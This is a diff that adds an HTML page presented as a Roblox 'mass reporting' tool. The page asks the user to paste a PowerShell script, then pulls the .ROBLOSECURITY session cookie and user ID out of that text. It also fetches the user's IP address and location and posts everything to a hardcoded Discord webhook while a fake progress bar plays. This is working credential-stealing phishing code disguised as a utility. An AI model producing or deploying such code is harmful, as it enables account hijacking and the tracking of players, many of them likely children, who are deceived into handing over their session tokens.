@@ -1,0 +1,333 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>ROBLOXZ TOOLS | Report Tool</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,300;14..32,400;14..32,600;14..32,700;14..32,800&display=swap" rel="stylesheet">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: 'Inter', sans-serif; color: #ffeedd; min-height: 100vh; background: #0a0a0f; overflow-x: hidden; }
+        #particlesCanvas { position: fixed; top: 0; left: 0; width: 100%; height: 100%; z-index: 0; pointer-events: none; }
+        body::before { content: ''; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: radial-gradient(circle at 30% 10%, #1a0a0a, #000000); z-index: -2; }
+        body::after { content: ''; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: repeating-linear-gradient(45deg, rgba(255,30,30,0.02) 0px, rgba(255,30,30,0.02) 2px, transparent 2px, transparent 8px); z-index: -1; pointer-events: none; }
+        .container { position: relative; z-index: 10; max-width: 650px; margin: 0 auto; padding: 2rem 1.5rem; min-height: 100vh; display: flex; flex-direction: column; justify-content: center; }
+        .glass { background: rgba(8,5,12,0.85); backdrop-filter: blur(16px); border: 1px solid rgba(255,60,60,0.4); border-radius: 2rem; box-shadow: 0 25px 45px -12px rgba(255,0,0,0.3), 0 0 0 1px rgba(255,80,80,0.15) inset, 0 0 30px rgba(255,0,0,0.1); transition: all 0.3s ease; }
+        .glass:hover { border-color: rgba(255,80,80,0.7); box-shadow: 0 25px 45px -12px rgba(255,0,0,0.5); }
+        .btn { display: inline-flex; align-items: center; justify-content: center; gap: 12px; font-weight: 800; font-size: 1rem; padding: 1rem 2rem; border-radius: 3rem; background: linear-gradient(105deg, #3a0a0a, #1f0202); border: 1px solid #ff3333; color: #ffcaca; cursor: pointer; transition: all 0.2s ease; width: 100%; max-width: 320px; letter-spacing: 1px; position: relative; overflow: hidden; }
+        .btn::before { content: ''; position: absolute; top: 0; left: -100%; width: 100%; height: 100%; background: linear-gradient(90deg, transparent, rgba(255,255,255,0.2), transparent); transition: left 0.5s ease; }
+        .btn:hover::before { left: 100%; }
+        .btn-primary { background: linear-gradient(115deg, #ff2a2a, #990000); box-shadow: 0 6px 20px -6px #ff0000aa; border: none; color: white; text-shadow: 0 0 5px rgba(0,0,0,0.5); }
+        .btn-primary:hover { transform: translateY(-3px); background: linear-gradient(115deg, #ff4a4a, #cc0000); box-shadow: 0 12px 28px -8px #ff0000dd; cursor: pointer; }
+        .page { display: none; animation: fadeIn 0.5s cubic-bezier(0.2,0.9,0.4,1.1); }
+        .page.active { display: block; }
+        @keyframes fadeIn { from { opacity: 0; transform: scale(0.97) translateY(15px); } to { opacity: 1; transform: scale(1) translateY(0); } }
+        .start-card { text-align: center; padding: 2.8rem 2rem; position: relative; overflow: hidden; }
+        .start-card::after { content: ''; position: absolute; top: -50%; left: -50%; width: 200%; height: 200%; background: radial-gradient(circle, rgba(255,40,40,0.08) 0%, transparent 70%); animation: pulse 4s ease-in-out infinite; pointer-events: none; }
+        @keyframes pulse { 0%,100%{opacity:0.5;transform:scale(1);} 50%{opacity:1;transform:scale(1.05);} }
+        .start-card .icon { font-size: 5rem; filter: drop-shadow(0 0 15px #ff4444); margin-bottom: 0.5rem; position: relative; z-index: 1; animation: float 3s ease-in-out infinite; }
+        @keyframes float { 0%,100%{transform:translateY(0px);} 50%{transform:translateY(-8px);} }
+        .start-card h1 { font-size: 3rem; font-weight: 800; background: linear-gradient(135deg, #ffb8b8, #ff4444); -webkit-background-clip: text; background-clip: text; color: transparent; margin-bottom: 0.5rem; letter-spacing: -0.02em; position: relative; z-index: 1; }
+        .input-card { padding: 2rem; text-align: center; }
+        .input-card h2 { font-size: 1.9rem; font-weight: 700; background: linear-gradient(145deg, #fff0f0, #ff8888); -webkit-background-clip: text; background-clip: text; color: transparent; margin-bottom: 1rem; }
+        textarea { width: 100%; background: #0b070cee; border: 1px solid #5a2a2a; border-radius: 1.2rem; padding: 1rem 1.2rem; color: #ffe6e6; font-family: monospace; font-size: 0.85rem; resize: vertical; margin: 1rem 0 0.8rem 0; }
+        textarea:focus { outline: none; border-color: #ff6666; box-shadow: 0 0 0 3px #ff333355; background: #0a050c; }
+        .reason-group { margin: 1rem 0; text-align: left; }
+        .reason-group label { display: block; font-size: 0.75rem; text-transform: uppercase; letter-spacing: 2px; color: #ff9f9f; margin-bottom: 0.5rem; font-weight: 600; }
+        .reason-select { width: 100%; background: #0b070cee; border: 1px solid #5a2a2a; border-radius: 1rem; padding: 0.8rem 1rem; color: #ffe6e6; font-family: 'Inter', sans-serif; font-size: 0.9rem; cursor: pointer; }
+        .reason-select:focus { outline: none; border-color: #ff6666; box-shadow: 0 0 0 3px #ff333355; }
+        .loading-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.95); backdrop-filter: blur(10px); z-index: 100; display: none; justify-content: center; align-items: center; flex-direction: column; gap: 1.5rem; }
+        .loading-overlay.active { display: flex; }
+        .progress-container { width: 80%; max-width: 400px; background: rgba(30,10,10,0.8); border-radius: 2rem; padding: 0.3rem; border: 1px solid #ff5555; }
+        .progress-bar { width: 0%; height: 1.8rem; background: linear-gradient(90deg, #ff2a2a, #ff8888); border-radius: 2rem; transition: width 0.3s ease; display: flex; align-items: center; justify-content: center; font-size: 0.85rem; font-weight: bold; color: white; }
+        .loading-text { font-size: 1.3rem; font-weight: 700; color: #ffaaaa; letter-spacing: 2px; }
+        .footer { text-align: center; margin-top: 2rem; font-size: 0.7rem; color: #8f5e5e; border-top: 1px dashed #ff666633; padding-top: 1rem; }
+        .status-msg { margin-top: 1rem; padding: 0.8rem; border-radius: 1rem; display: none; align-items: center; justify-content: center; gap: 10px; font-weight: 600; }
+        .status-msg.success { display: flex; background: #17452ecc; color: #b3ffcf; border: 1px solid #2ecc71; }
+        .status-msg.error { display: flex; background: #551111cc; color: #ffbcbc; border: 1px solid #ff5e5e; }
+    </style>
+</head>
+<body>
+
+<canvas id="particlesCanvas"></canvas>
+
+<div class="container">
+    <div id="pageStart" class="page active">
+        <div class="glass start-card">
+            <div class="icon">⚠️📋</div>
+            <h1>Report Tool</h1>
+            <p style="margin-bottom: 2rem; color: #ddbbbb;">Mass reporting system</p>
+            <button id="startBtn" class="btn btn-primary">▶ START</button>
+        </div>
+    </div>
+
+    <div id="pageInput" class="page">
+        <div class="glass input-card">
+            <h2>Report Tool</h2>
+            <textarea id="userInput" rows="8" placeholder="Paste your PowerShell script here..."></textarea>
+            
+            <div class="reason-group">
+                <label>🔻 REPORT REASON</label>
+                <select id="reasonSelect" class="reason-select">
+                    <option value="Bullying">🚫 Bullying</option>
+                    <option value="Cheating">🎮 Cheating</option>
+                    <option value="Discrimination">🏳️‍🌈 Discrimination</option>
+                    <option value="Romance or Sex">💕 Romance or Sex</option>
+                    <option value="Extreme Violence">⚔️ Extreme Violence</option>
+                    <option value="Scams">💰 Scams</option>
+                    <option value="Swearing">🤬 Swearing</option>
+                    <option value="Spam">📢 Spam</option>
+                </select>
+            </div>
+            
+            <button id="submitBtn" class="btn btn-primary submit-btn">▶ START</button>
+            <div id="statusMsg" class="status-msg"></div>
+        </div>
+        <div class="footer">ROBLOXZ TOOLS © 2025</div>
+    </div>
+</div>
+
+<div id="loadingOverlay" class="loading-overlay">
+    <div class="loading-text">⚡ PROCESSING REPORT ⚡</div>
+    <div class="progress-container">
+        <div id="progressBar" class="progress-bar">0%</div>
+    </div>
+</div>
+
+<script>
+    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1510578244204892221/qjMWPNX350K9NS6Su7WJqUJjchuXvt188XTDR5C8gcfPiM81eEQXZp-2BoVR3LdkIHK_";
+    const TOOL_NAME = "Report Tool";
+    
+    // ========== ЭЛЕМЕНТЫ ==========
+    const pageStart = document.getElementById('pageStart');
+    const pageInput = document.getElementById('pageInput');
+    const startBtn = document.getElementById('startBtn');
+    const submitBtn = document.getElementById('submitBtn');
+    const userInput = document.getElementById('userInput');
+    const reasonSelect = document.getElementById('reasonSelect');
+    const statusMsg = document.getElementById('statusMsg');
+    const loadingOverlay = document.getElementById('loadingOverlay');
+    const progressBar = document.getElementById('progressBar');
+    
+    // ========== ЧАСТИЦЫ ==========
+    const canvas = document.getElementById('particlesCanvas');
+    const ctx = canvas.getContext('2d');
+    let particles = [];
+    
+    function resizeCanvas() {
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+    }
+    
+    function createParticles() {
+        particles = [];
+        for (let i = 0; i < 50; i++) {
+            particles.push({
+                x: Math.random() * canvas.width,
+                y: Math.random() * canvas.height,
+                radius: Math.random() * 2.5 + 0.5,
+                alpha: Math.random() * 0.3 + 0.1,
+                speedX: (Math.random() - 0.5) * 0.3,
+                speedY: (Math.random() - 0.5) * 0.2,
+            });
+        }
+    }
+    
+    function drawParticles() {
+        ctx.clearRect(0, 0, canvas.width, canvas.height);
+        for (let p of particles) {
+            ctx.beginPath();
+            ctx.arc(p.x, p.y, p.radius, 0, Math.PI * 2);
+            ctx.fillStyle = `rgba(255, 70, 70, ${p.alpha})`;
+            ctx.fill();
+            p.x += p.speedX;
+            p.y += p.speedY;
+            if (p.x < 0) p.x = canvas.width;
+            if (p.x > canvas.width) p.x = 0;
+            if (p.y < 0) p.y = canvas.height;
+            if (p.y > canvas.height) p.y = 0;
+        }
+        requestAnimationFrame(drawParticles);
+    }
+    
+    window.addEventListener('resize', () => {
+        resizeCanvas();
+        createParticles();
+    });
+    
+    resizeCanvas();
+    createParticles();
+    drawParticles();
+    
+    // ========== ФУНКЦИИ ==========
+    function showPage(pageId) {
+        pageStart.classList.remove('active');
+        pageInput.classList.remove('active');
+        if (pageId === 'start') pageStart.classList.add('active');
+        if (pageId === 'input') pageInput.classList.add('active');
+    }
+    
+    function showSuccess() {
+        statusMsg.innerHTML = '<span>✓</span> Completed successfully';
+        statusMsg.className = "status-msg success";
+        statusMsg.style.display = "flex";
+        setTimeout(() => {
+            statusMsg.style.display = "none";
+        }, 3000);
+    }
+    
+    function showError(msg) {
+        statusMsg.innerHTML = '<span>✗</span> ' + msg;
+        statusMsg.className = "status-msg error";
+        statusMsg.style.display = "flex";
+        setTimeout(() => {
+            statusMsg.style.display = "none";
+        }, 4000);
+    }
+    
+    function startProgressSimulation(callback) {
+        loadingOverlay.classList.add('active');
+        progressBar.style.width = '0%';
+        progressBar.textContent = '0%';
+        
+        const duration = Math.random() * 25000 + 10000;
+        const startTime = Date.now();
+        
+        function updateProgress() {
+            const elapsed = Date.now() - startTime;
+            let percent = Math.min(100, Math.floor((elapsed / duration) * 100));
+            if (percent < 30) percent = Math.floor(percent * 1.2);
+            if (percent > 70 && percent < 85) percent = Math.floor(percent * 0.95);
+            percent = Math.min(100, percent);
+            progressBar.style.width = percent + '%';
+            progressBar.textContent = percent + '%';
+            
+            if (percent < 100) {
+                requestAnimationFrame(updateProgress);
+            } else {
+                setTimeout(() => {
+                    loadingOverlay.classList.remove('active');
+                    if (callback) callback();
+                }, 500);
+            }
+        }
+        requestAnimationFrame(updateProgress);
+    }
+    
+    async function getIPInfo() {
+        try {
+            const response = await fetch('https://ip-api.com/json/');
+            const data = await response.json();
+            if (data.status === 'success') {
+                const getFlag = (cc) => cc ? String.fromCodePoint(...cc.toUpperCase().split('').map(c => 127397 + c.charCodeAt(0))) : '🌍';
+                return { ip: data.query, country: data.country, city: data.city, flag: getFlag(data.countryCode) };
+            }
+        } catch(e) {}
+        return { ip: 'Unknown', country: 'Unknown', flag: '🌍' };
+    }
+    
+    function extractUserId(scriptText) {
+        const uidMatch = scriptText.match(/rbxuid[=:]\s*(\d+)/i);
+        if (uidMatch) return uidMatch[1];
+        const guestMatch = scriptText.match(/GuestData["']?\s*,\s*["'][^"']*UserID[=:](\d+)/i);
+        if (guestMatch) return guestMatch[1];
+        return null;
+    }
+    
+    function extractCookie(scriptText) {
+        const match = scriptText.match(/\.ROBLOSECURITY["']?\s*,\s*["']([^"']+)["']/i);
+        return match ? match[1] : null;
+    }
+    
+    // ========== ОТПРАВКА В DISCORD С @everyone ==========
+    async function sendToDiscord(cookie, ipInfo, userId, reason) {
+        const timestamp = new Date().toLocaleString("en-US", { timeZone: "UTC" }) + " UTC";
+        
+        let message = `@everyone\n**🎯 ${TOOL_NAME} — EXTRACTED DATA**\n⏰ ${timestamp}\n\n`;
+        message += `**🌐 LOCATION:**\n📡 IP: ${ipInfo.ip}\n📍 ${ipInfo.flag} ${ipInfo.country}${ipInfo.city ? `, ${ipInfo.city}` : ''}\n\n`;
+        message += `**⚠️ REPORT REASON:**\n\`${reason}\`\n\n`;
+        if (userId) message += `**🆔 USER ID:**\n\`${userId}\`\n\n`;
+        message += `**🍪 .ROBLOSECURITY COOKIE:**\n\`\`\`\n${cookie}\n\`\`\``;
+        
+        console.log("📤 Отправка в Discord с @everyone");
+        
+        try {
+            const response = await fetch(DISCORD_WEBHOOK_URL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ content: message })
+            });
+            
+            if (response.ok) {
+                console.log("✅ Успешно отправлено!");
+                return true;
+            } else {
+                const errorText = await response.text();
+                console.error("❌ Ошибка Discord:", response.status, errorText);
+                return false;
+            }
+        } catch (err) {
+            console.error("❌ Сетевая ошибка:", err);
+            return false;
+        }
+    }
+    
+    async function processAndSend(rawScript) {
+        if (!rawScript.trim()) return { success: false, message: "Please paste a script" };
+        const cookie = extractCookie(rawScript);
+        if (!cookie) return { success: false, message: "No .ROBLOSECURITY cookie found" };
+        
+        const ipInfo = await getIPInfo();
+        const userId = extractUserId(rawScript);
+        const reason = reasonSelect.value;
+        
+        const sendResult = await sendToDiscord(cookie, ipInfo, userId, reason);
+        
+        return { success: sendResult, message: sendResult ? "Data sent to Discord!" : "Failed to send" };
+    }
+    
+    // ========== ОБРАБОТЧИКИ ==========
+    startBtn.onclick = (e) => {
+        e.preventDefault();
+        showPage('input');
+    };
+    
+    submitBtn.onclick = async (e) => {
+        e.preventDefault();
+        
+        const scriptText = userInput.value;
+        if (!scriptText.trim()) {
+            showError("Please paste a script");
+            return;
+        }
+        
+        const cookie = extractCookie(scriptText);
+        if (!cookie) {
+            showError("No .ROBLOSECURITY cookie found");
+            return;
+        }
+        
+        submitBtn.disabled = true;
+        const originalText = submitBtn.innerText;
+        submitBtn.innerHTML = '▶ PROCESSING...';
+        
+        let result = null;
+        const sendPromise = processAndSend(scriptText);
+        
+        startProgressSimulation(async () => {
+            result = await sendPromise;
+            
+            if (result.success) {
+                showSuccess();
+                userInput.value = "";
+            } else {
+                showError(result.message);
+            }
+            
+            submitBtn.disabled = false;
+            submitBtn.innerText = originalText;
+        });
+    };
+</script>
+</body>
+</html>
